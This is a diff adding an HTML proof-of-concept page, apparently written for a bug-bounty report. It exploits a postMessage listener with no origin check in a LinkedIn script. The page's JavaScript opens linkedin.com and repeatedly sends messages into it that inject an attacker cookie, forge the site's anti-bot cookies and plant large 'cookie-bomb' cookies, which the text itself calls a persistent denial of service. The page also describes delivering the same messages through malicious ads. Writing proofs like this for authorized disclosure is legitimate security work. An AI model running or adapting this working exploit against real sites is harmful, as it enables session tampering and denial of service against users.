@@ -1,0 +1,74 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>PoC — DUsWKvhH.js Cookie Injection (live-target attacker template)</title>
+<style>
+  body{font:14px/1.5 -apple-system,Segoe UI,Roboto,sans-serif;max-width:900px;margin:24px auto;padding:0 16px;color:#111}
+  pre{background:#0d1117;color:#c9d1d9;padding:12px;border-radius:6px;overflow:auto;font-size:12px}
+  .note{background:#fff8c5;border:1px solid #d4a72c;border-radius:6px;padding:10px}
+  .warn{background:#ffebe9;border:1px solid #cf222e;border-radius:6px;padding:10px}
+  button{font-size:14px;padding:8px 14px;border:1px solid #888;border-radius:6px;background:#f6f8fa;cursor:pointer}
+  code{background:#eff1f3;padding:1px 4px;border-radius:3px}
+</style>
+</head>
+<body>
+<h1>Live-target attacker template — <code>window.opener</code> vector</h1>
+
+<p class="warn"><b>Authorization required.</b> Only run this against a target you are authorized to test
+(LinkedIn's bug-bounty program). It is a report artifact demonstrating reachability; the actual cookie write
+is proven deterministically in <code>poc-local-repro.html</code>.</p>
+
+<p class="note"><b>How the vulnerable listener is reachable cross-context.</b> <code>DUsWKvhH.js</code> registers
+<code>window.addEventListener("message", m)</code> with no <code>event.origin</code>/<code>event.source</code> check,
+during the Human Security Enforcer flow (bot checkpoint / "postAction" / scraping paths). The listener lives for
+~200&nbsp;ms per invocation. Any window holding a reference to the LinkedIn window can deliver a message to it:
+<ul>
+  <li><b>Co-resident frame (most reliable):</b> a malicious ad rendered into LinkedIn's own ad <code>&lt;iframe&gt;</code> calls <code>top.postMessage(...)</code>. No opener needed.</li>
+  <li><b>Opener vector (shown below):</b> attacker page opens LinkedIn with <code>window.open</code> and floods it with messages so one lands whenever the 200&nbsp;ms listener is live.</li>
+  <li><b>Vendor compromise:</b> <code>li.protechts.net</code> (the intended sender, loaded as <code>index_stg.html</code> — staging) is trusted implicitly.</li>
+</ul></p>
+
+<button onclick="run()">Open LinkedIn and start injection loop</button>
+<p>Injected payload: <code>attacker_injected</code>, forged <code>_px3/_pxhd/pxcts</code>, plus a cookie-bomb set.</p>
+
+<pre id="log">idle</pre>
+
+<script>
+// Realistic attacker page. Opens the target and repeatedly posts the injection
+// payloads. Because the handler is armed only ~200ms per HS-enforcer invocation,
+// the attacker sprays messages on a short interval so at least one lands inside a
+// live window. Cross-origin postMessage to a window reference is always permitted;
+// only READING the target's response is blocked by SOP — and this exploit only needs
+// to WRITE, so SOP does not hinder it.
+var future = "Tue, 01 Jan 2030 00:00:00 GMT";
+var payloads = [
+  {type:"cookie", name:"attacker_injected", value:"pwned", expires:future},
+  {type:"getHSCookiesResponse", cookies:[
+    {name:"_px3",  value:"ATTACKER_FORGED_PX3",  expires:future},
+    {name:"_pxhd", value:"ATTACKER_FORGED_PXHD", expires:future},
+    {name:"pxcts", value:"ATTACKER_FORGED_PXCTS",expires:future}
+  ]}
+];
+// cookie-bomb (persistent DoS): many large cookies via the branch that does NOT unbind the listener
+var big = "A".repeat(3800);
+for (var i=0;i<15;i++) payloads.push({type:"cookie", name:"bomb_"+i, value:big, expires:future});
+
+function log(s){ document.getElementById('log').textContent = s; }
+
+function run(){
+  var target = "https://www.linkedin.com/";           // any page that runs the HS-enforcer flow
+  var w = window.open(target, "li");
+  if(!w){ log("popup blocked — click again / allow popups"); return; }
+  var sprays = 0;
+  var iv = setInterval(function(){
+    try {
+      payloads.forEach(function(p){ w.postMessage(p, "*"); });   // "*" — we don't care about target's origin
+    } catch(e){}
+    if(++sprays > 600){ clearInterval(iv); log("done ("+sprays+" spray cycles). Check cookies on the LinkedIn tab (DevTools ▶ Application ▶ Cookies)."); }
+    else log("spraying injection payloads into the LinkedIn window… cycle "+sprays);
+  }, 100);
+}
+</script>
+</body>
+</html>
